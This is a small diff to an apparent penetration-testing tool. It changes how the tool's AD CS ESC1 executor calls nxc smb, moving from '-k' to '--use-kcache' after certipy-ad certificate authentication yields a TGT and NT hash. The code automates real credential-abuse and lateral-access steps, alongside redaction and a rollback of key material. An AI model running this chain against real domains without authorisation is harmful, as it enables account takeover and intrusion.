@@ -72,7 +72,7 @@ class ADCSRequestExecutor(ADCSESC1Executor):
                 f"{' '.join(redact_argv(flags))} -target {v['ca_host']}{scheme} ({name})")
         return requests + [
             f"certipy-ad auth -pfx *** -dc-ip {ctx.config.dc_ip} (PKINIT -> TGT + NT hash)",
-            f"nxc smb {v['target_host']} -k (ticket-backed access = proof)",
+            f"nxc smb {v['target_host']} --use-kcache (ticket-backed access = proof)",
             "ROLLBACK: destroy all issued .pfx / .ccache key material; verify file absence",
         ]
 
@@ -146,7 +146,7 @@ class ADCSRequestExecutor(ADCSESC1Executor):
 
         access_ok = False
         if auth_ok:
-            argv = ["nxc", "smb", v["target_host"], "-k",
+            argv = ["nxc", "smb", v["target_host"], "--use-kcache",
                     *netresolve.nxc_kerberos_flags(cfg)]
             res = ctx.runner.run(argv, timeout=cfg.tool_timeout_s, cwd=str(out_dir),
                                  env={"KRB5CCNAME": ccache} if ccache else None)
